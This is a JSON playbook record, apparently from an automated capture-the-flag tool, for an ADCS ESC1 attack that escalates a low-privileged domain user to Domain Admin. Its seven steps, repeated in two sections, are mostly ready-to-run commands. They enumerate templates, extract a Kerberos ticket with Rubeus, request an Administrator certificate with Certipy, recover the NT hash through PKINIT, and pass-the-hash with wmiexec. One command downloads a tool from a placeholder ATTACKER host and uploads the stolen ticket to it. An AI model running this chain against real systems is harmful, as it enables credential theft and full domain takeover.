@@ -1,0 +1,599 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "certutil -ADCA output listing the CA and template",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Template flags: CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT and RA signature count 0",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Issued certificate with the privileged SAN UPN",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "PKINIT NT hash or a successful privileged file read",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Certipy reports the requested UPN in the issued certificate",
+      "certipy auth returns the privileged account NT hash",
+      "The privileged flag file is readable with pass-the-hash"
+    ],
+    "artifacts": [
+      "template enumeration output",
+      "administrator.pfx",
+      "PKINIT hash",
+      "flag file output"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "certreq -new fails with 0x80070002 because the IIS app-pool profile is not loaded",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "The template requires manager approval or an RA signature",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "The certificate SAN UPN does not match the target account",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "Clock skew or DNS prevents PKINIT",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 15,
+    "max_minutes": 60,
+    "notes": "Certificate enrollment and PKINIT are fast once a ccache or credentials are available."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "active-directory-adcs-esc1-tgtdeleg-certipy",
+  "technique_id": "TECH-BC6EBDDCABE4E5D3",
+  "name": "ADCS ESC1 — impersonate a privileged account with an enrollee-supplied SAN (tgtdeleg + Certipy)",
+  "category": "active-directory",
+  "schema_category": "",
+  "subcategory": "adcs",
+  "platform": "Active Directory Certificate Services enterprise CA on Windows Server; low-privileged domain user context",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Active Directory",
+    "ADCS",
+    "PKINIT",
+    "Kerberos",
+    "Certificate Templates"
+  ],
+  "description": "ESC1 is an ADCS misconfiguration where a certificate template allows the enrollee to supply the subject/SAN and is enrollable by low-privileged users, with a client-authentication EKU. A member of Domain Users can request a certificate whose SAN UPN is a Domain Admin, then use PKINIT to obtain that account's TGT and NT hash. When the foothold is an IIS app-pool identity without a loaded user profile, request creation on the host fails with 0x80070002; extracting the current-user TGT with Rubeus tgtdeleg and running Certipy from the attacker avoids the profile problem.",
+  "concept": "Escalate from a low-privileged domain account to Domain Admin by requesting an ESC1 certificate with an Administrator SAN UPN and authenticating via PKINIT.",
+  "objective": "Escalate from a low-privileged domain account to Domain Admin by requesting an ESC1 certificate with an Administrator SAN UPN and authenticating via PKINIT.",
+  "prerequisites": [
+    "A low-privileged domain account or code execution as one",
+    "An enterprise CA reachable over RPC/LDAP",
+    "A template with enrollee-supplied subject and client-auth EKU"
+  ],
+  "indicators": [
+    "certutil -ADCA lists an enterprise CA with a non-default template such as PrivClientAuth",
+    "certutil -v -Template <name> shows TemplatePropSubjectNameFlags = 1 (CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT)",
+    "TemplatePropRASignatureCount = 0 (no manager approval / RA signature)",
+    "TemplatePropEKUs includes 1.3.6.1.5.5.7.3.2 Client Authentication",
+    "Template security descriptor grants Enroll to Domain Users or Authenticated Users"
+  ],
+  "flag_method": {
+    "method": "PKINIT as the impersonated Domain Admin yields the NT hash, which is used for pass-the-hash and reading the privileged flag file.",
+    "location": "C:\\Users\\Administrator\\Desktop\\root.txt (or C:\\root.txt on some builds).",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "ESC1 needs four conditions together: enrollee-supplied subject, no RA signature/approval, client-auth EKU, and an enrollable low-privileged principal.",
+    "On an IIS app-pool identity the user profile may not be loaded; certreq -new then fails with 0x80070002 and no request file. Do not fight it — extract a TGT and request the certificate from the attacker.",
+    "Rubeus tgtdeleg works without the account password and is ideal when only code execution as the service identity is available.",
+    "Certipy v5 uses -no-pass with -k to consume a ccache without prompting.",
+    "PKINIT requires the certificate SAN UPN to match the target account and reasonable clock skew.",
+    "impacket-wmiexec with -hashes is a reliable pass-the-hash follow-up on domain controllers."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-11-29"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated end-to-end in an authorized AD lab: template flags confirmed ESC1, tgtdeleg produced a usable TGT from an IIS app-pool identity, Certipy requested an Administrator-UPN certificate over Kerberos, PKINIT returned the Administrator NT hash, and wmiexec read the privileged flag. No live credentials or flags are stored here.",
+    "evidence": "certutil template output showed CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT and zero RA signatures; Certipy req reported the Administrator UPN; certipy auth returned an NT hash; wmiexec printed the root flag.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-30T04:12:09.456470+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated end-to-end in an authorized AD lab: template flags confirmed ESC1, tgtdeleg produced a usable TGT from an IIS app-pool identity, Certipy requested an Administrator-UPN certificate over Kerberos, PKINIT returned the Administrator NT hash, and wmiexec read the privileged flag. No live credentials or flags are stored here. certutil template output showed CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT and zero RA signatures; Certipy req reported the Administrator UPN; certipy auth returned an NT hash; wmiexec printed the root flag.",
+  "when": {
+    "signals": [
+      "Low-privileged domain user needs privilege escalation in an AD environment",
+      "ADCS enterprise CA present and templates are enrollable by Domain Users",
+      "A template permits enrollee-supplied subject with Client Authentication EKU",
+      "The foothold is an IIS/service identity whose user profile is not loaded (certreq -new returns 0x80070002)"
+    ],
+    "services": [
+      "ldap",
+      "kerberos",
+      "rpc",
+      "smb"
+    ],
+    "os": "Windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "enumerate-ca",
+      "order": 1,
+      "phase": "recon",
+      "title": "Enumerate the enterprise CA and its templates",
+      "action": "Run certutil in the current user context to list AD-registered CAs and their published templates. Identify unusual templates and the CA's DNS hostname.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certutil -ADCA",
+      "commands": [
+        {
+          "shell": "certutil -ADCA",
+          "description": "",
+          "expected": "CA name, dNSHostName, and a certificateTemplates list including the suspect template."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "CA name, dNSHostName, and a certificateTemplates list including the suspect template.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Certipy find -u USER -p PASS -dc-ip DC or Certify.exe find /vulnerable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "confirm-esc1",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Confirm the template is ESC1",
+      "action": "Inspect the template flags. ESC1 requires enrollee-supplied subject, no RA signature, a client-auth EKU, and an enrollable principal. Also read the AD template object if needed.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certutil -v -Template TEMPLATE_NAME; certutil -v -ADTemplate TEMPLATE_NAME",
+      "commands": [
+        {
+          "shell": "certutil -v -Template TEMPLATE_NAME; certutil -v -ADTemplate TEMPLATE_NAME",
+          "description": "",
+          "expected": "TemplatePropSubjectNameFlags = 1; TemplatePropRASignatureCount = 0; Client Authentication EKU; Allow Enroll for Domain Users."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "TemplatePropSubjectNameFlags = 1; TemplatePropRASignatureCount = 0; Client Authentication EKU; Allow Enroll for Domain Users.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check msPKI-Enrollment-Flag and msPKI-RA-Signature directly with ldapsearch or Certipy find.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "get-tgt",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Extract the current user's TGT with Rubeus tgtdeleg",
+      "action": "When the foothold is a service account without a usable profile, do not create the certificate key on the host. Instead, obtain the current logon session's TGT via the delegation trick, exfiltrate the base64 kirbi, and request the certificate from the attacker machine.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -o C:\\Windows\\Temp\\Rubeus.exe http://ATTACKER/Rubeus.exe & C:\\Windows\\Temp\\Rubeus.exe tgtdeleg /nowrap > C:\\Windows\\Temp\\tgt.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\tgt.txt http://ATTACKER/up/tgt",
+      "commands": [
+        {
+          "shell": "curl -s -o C:\\Windows\\Temp\\Rubeus.exe http://ATTACKER/Rubeus.exe & C:\\Windows\\Temp\\Rubeus.exe tgtdeleg /nowrap > C:\\Windows\\Temp\\tgt.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\tgt.txt http://ATTACKER/up/tgt",
+          "description": "",
+          "expected": "Rubeus prints 'base64(ticket.kirbi):' followed by a long base64 blob; the upload contains it."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Rubeus prints 'base64(ticket.kirbi):' followed by a long base64 blob; the upload contains it.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Rubeus asktgt with a password/hash if available, or run Certify.exe request on the host if its profile supports key creation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "convert-ccache",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Convert the kirbi ticket to a ccache",
+      "action": "Strip whitespace from the base64 blob, decode it to a .kirbi, and convert it to MIT ccache format. Point KRB5CCNAME at the ccache.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "impacket-ticketConverter svc.kirbi svc.ccache; export KRB5CCNAME=$PWD/svc.ccache; klist -c $KRB5CCNAME",
+      "commands": [
+        {
+          "shell": "impacket-ticketConverter svc.kirbi svc.ccache; export KRB5CCNAME=$PWD/svc.ccache; klist -c $KRB5CCNAME",
+          "description": "",
+          "expected": "klist shows the krbtgt service ticket for the low-privileged user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "klist shows the krbtgt service ticket for the low-privileged user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If conversion fails, confirm the base64 blob is complete and starts with doIF; re-run tgtdeleg.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "request-certificate",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Request the ESC1 certificate as the privileged UPN",
+      "action": "Use Certipy with the ccache (no password) to request the vulnerable template and set the SAN UPN to the target account. Certipy creates the key locally, submits the request over RPC, and saves a PFX.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certipy req -u 'USER@DOMAIN.LOCAL' -k -no-pass -target CA_HOST.DOMAIN.LOCAL -dc-ip DC_IP -dc-host DC_HOST.DOMAIN.LOCAL -ca 'CA-NAME' -template TEMPLATE_NAME -upn 'Administrator@DOMAIN.LOCAL'",
+      "commands": [
+        {
+          "shell": "certipy req -u 'USER@DOMAIN.LOCAL' -k -no-pass -target CA_HOST.DOMAIN.LOCAL -dc-ip DC_IP -dc-host DC_HOST.DOMAIN.LOCAL -ca 'CA-NAME' -template TEMPLATE_NAME -upn 'Administrator@DOMAIN.LOCAL'",
+          "description": "",
+          "expected": "Certipy reports 'Got certificate with UPN Administrator@DOMAIN.LOCAL' and writes administrator.pfx."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Certipy reports 'Got certificate with UPN Administrator@DOMAIN.LOCAL' and writes administrator.pfx.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Add -ns DC_IP for DNS; use -dcom or -web if RPC is blocked; verify the template name and CA hostname.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "pkinit-hash",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "Authenticate with the certificate and recover the NT hash",
+      "action": "Use PKINIT with the PFX. Certipy obtains a TGT for the impersonated account and then requests the NT hash over Kerberos.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certipy auth -pfx administrator.pfx -dc-ip DC_IP -domain DOMAIN.LOCAL",
+      "commands": [
+        {
+          "shell": "certipy auth -pfx administrator.pfx -dc-ip DC_IP -domain DOMAIN.LOCAL",
+          "description": "",
+          "expected": "Certipy prints the Administrator NT hash and saves administrator.ccache."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Certipy prints the Administrator NT hash and saves administrator.ccache.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check clock skew, DNS, and that the certificate SAN UPN matches the account; use -dc-host or -ns if needed.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "use-hash",
+      "order": 7,
+      "phase": "post_exploitation",
+      "title": "Use the hash to read the flag",
+      "action": "Pass-the-hash with impacket-wmiexec (less noisy than psexec) and read the privileged flag file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "impacket-wmiexec -hashes LMHASH:NTHASH -dc-ip DC_IP DOMAIN.LOCAL/Administrator@TARGET 'cmd /c type C:\\Users\\Administrator\\Desktop\\root.txt'",
+      "commands": [
+        {
+          "shell": "impacket-wmiexec -hashes LMHASH:NTHASH -dc-ip DC_IP DOMAIN.LOCAL/Administrator@TARGET 'cmd /c type C:\\Users\\Administrator\\Desktop\\root.txt'",
+          "description": "",
+          "expected": "The command output contains the privileged flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The command output contains the privileged flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use impacket-psexec or smbexec if WMI is blocked; try C:\\root.txt if the desktop path differs.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "enumerate-ca",
+      "order": 1,
+      "phase": "recon",
+      "title": "Enumerate the enterprise CA and its templates",
+      "action": "Run certutil in the current user context to list AD-registered CAs and their published templates. Identify unusual templates and the CA's DNS hostname.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certutil -ADCA",
+      "commands": [
+        {
+          "shell": "certutil -ADCA",
+          "description": "",
+          "expected": "CA name, dNSHostName, and a certificateTemplates list including the suspect template."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "CA name, dNSHostName, and a certificateTemplates list including the suspect template.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Certipy find -u USER -p PASS -dc-ip DC or Certify.exe find /vulnerable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "confirm-esc1",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Confirm the template is ESC1",
+      "action": "Inspect the template flags. ESC1 requires enrollee-supplied subject, no RA signature, a client-auth EKU, and an enrollable principal. Also read the AD template object if needed.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certutil -v -Template TEMPLATE_NAME; certutil -v -ADTemplate TEMPLATE_NAME",
+      "commands": [
+        {
+          "shell": "certutil -v -Template TEMPLATE_NAME; certutil -v -ADTemplate TEMPLATE_NAME",
+          "description": "",
+          "expected": "TemplatePropSubjectNameFlags = 1; TemplatePropRASignatureCount = 0; Client Authentication EKU; Allow Enroll for Domain Users."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "TemplatePropSubjectNameFlags = 1; TemplatePropRASignatureCount = 0; Client Authentication EKU; Allow Enroll for Domain Users.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check msPKI-Enrollment-Flag and msPKI-RA-Signature directly with ldapsearch or Certipy find.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "get-tgt",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Extract the current user's TGT with Rubeus tgtdeleg",
+      "action": "When the foothold is a service account without a usable profile, do not create the certificate key on the host. Instead, obtain the current logon session's TGT via the delegation trick, exfiltrate the base64 kirbi, and request the certificate from the attacker machine.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -o C:\\Windows\\Temp\\Rubeus.exe http://ATTACKER/Rubeus.exe & C:\\Windows\\Temp\\Rubeus.exe tgtdeleg /nowrap > C:\\Windows\\Temp\\tgt.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\tgt.txt http://ATTACKER/up/tgt",
+      "commands": [
+        {
+          "shell": "curl -s -o C:\\Windows\\Temp\\Rubeus.exe http://ATTACKER/Rubeus.exe & C:\\Windows\\Temp\\Rubeus.exe tgtdeleg /nowrap > C:\\Windows\\Temp\\tgt.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\tgt.txt http://ATTACKER/up/tgt",
+          "description": "",
+          "expected": "Rubeus prints 'base64(ticket.kirbi):' followed by a long base64 blob; the upload contains it."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Rubeus prints 'base64(ticket.kirbi):' followed by a long base64 blob; the upload contains it.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Rubeus asktgt with a password/hash if available, or run Certify.exe request on the host if its profile supports key creation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "convert-ccache",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Convert the kirbi ticket to a ccache",
+      "action": "Strip whitespace from the base64 blob, decode it to a .kirbi, and convert it to MIT ccache format. Point KRB5CCNAME at the ccache.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "impacket-ticketConverter svc.kirbi svc.ccache; export KRB5CCNAME=$PWD/svc.ccache; klist -c $KRB5CCNAME",
+      "commands": [
+        {
+          "shell": "impacket-ticketConverter svc.kirbi svc.ccache; export KRB5CCNAME=$PWD/svc.ccache; klist -c $KRB5CCNAME",
+          "description": "",
+          "expected": "klist shows the krbtgt service ticket for the low-privileged user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "klist shows the krbtgt service ticket for the low-privileged user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If conversion fails, confirm the base64 blob is complete and starts with doIF; re-run tgtdeleg.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "request-certificate",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Request the ESC1 certificate as the privileged UPN",
+      "action": "Use Certipy with the ccache (no password) to request the vulnerable template and set the SAN UPN to the target account. Certipy creates the key locally, submits the request over RPC, and saves a PFX.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certipy req -u 'USER@DOMAIN.LOCAL' -k -no-pass -target CA_HOST.DOMAIN.LOCAL -dc-ip DC_IP -dc-host DC_HOST.DOMAIN.LOCAL -ca 'CA-NAME' -template TEMPLATE_NAME -upn 'Administrator@DOMAIN.LOCAL'",
+      "commands": [
+        {
+          "shell": "certipy req -u 'USER@DOMAIN.LOCAL' -k -no-pass -target CA_HOST.DOMAIN.LOCAL -dc-ip DC_IP -dc-host DC_HOST.DOMAIN.LOCAL -ca 'CA-NAME' -template TEMPLATE_NAME -upn 'Administrator@DOMAIN.LOCAL'",
+          "description": "",
+          "expected": "Certipy reports 'Got certificate with UPN Administrator@DOMAIN.LOCAL' and writes administrator.pfx."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Certipy reports 'Got certificate with UPN Administrator@DOMAIN.LOCAL' and writes administrator.pfx.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Add -ns DC_IP for DNS; use -dcom or -web if RPC is blocked; verify the template name and CA hostname.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "pkinit-hash",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "Authenticate with the certificate and recover the NT hash",
+      "action": "Use PKINIT with the PFX. Certipy obtains a TGT for the impersonated account and then requests the NT hash over Kerberos.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "certipy auth -pfx administrator.pfx -dc-ip DC_IP -domain DOMAIN.LOCAL",
+      "commands": [
+        {
+          "shell": "certipy auth -pfx administrator.pfx -dc-ip DC_IP -domain DOMAIN.LOCAL",
+          "description": "",
+          "expected": "Certipy prints the Administrator NT hash and saves administrator.ccache."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Certipy prints the Administrator NT hash and saves administrator.ccache.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check clock skew, DNS, and that the certificate SAN UPN matches the account; use -dc-host or -ns if needed.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "use-hash",
+      "order": 7,
+      "phase": "post_exploitation",
+      "title": "Use the hash to read the flag",
+      "action": "Pass-the-hash with impacket-wmiexec (less noisy than psexec) and read the privileged flag file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "impacket-wmiexec -hashes LMHASH:NTHASH -dc-ip DC_IP DOMAIN.LOCAL/Administrator@TARGET 'cmd /c type C:\\Users\\Administrator\\Desktop\\root.txt'",
+      "commands": [
+        {
+          "shell": "impacket-wmiexec -hashes LMHASH:NTHASH -dc-ip DC_IP DOMAIN.LOCAL/Administrator@TARGET 'cmd /c type C:\\Users\\Administrator\\Desktop\\root.txt'",
+          "description": "",
+          "expected": "The command output contains the privileged flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The command output contains the privileged flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use impacket-psexec or smbexec if WMI is blocked; try C:\\root.txt if the desktop path differs.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "certutil",
+    "Rubeus.exe",
+    "Certify.exe",
+    "impacket-ticketConverter",
+    "certipy",
+    "impacket-wmiexec",
+    "ctf-exec"
+  ],
+  "playbook_type": "technique",
+  "success_count": 3,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-30T04:12:09.456848+00:00",
+  "updated_at": "2026-11-30T04:35:07.220993+00:00"
+}
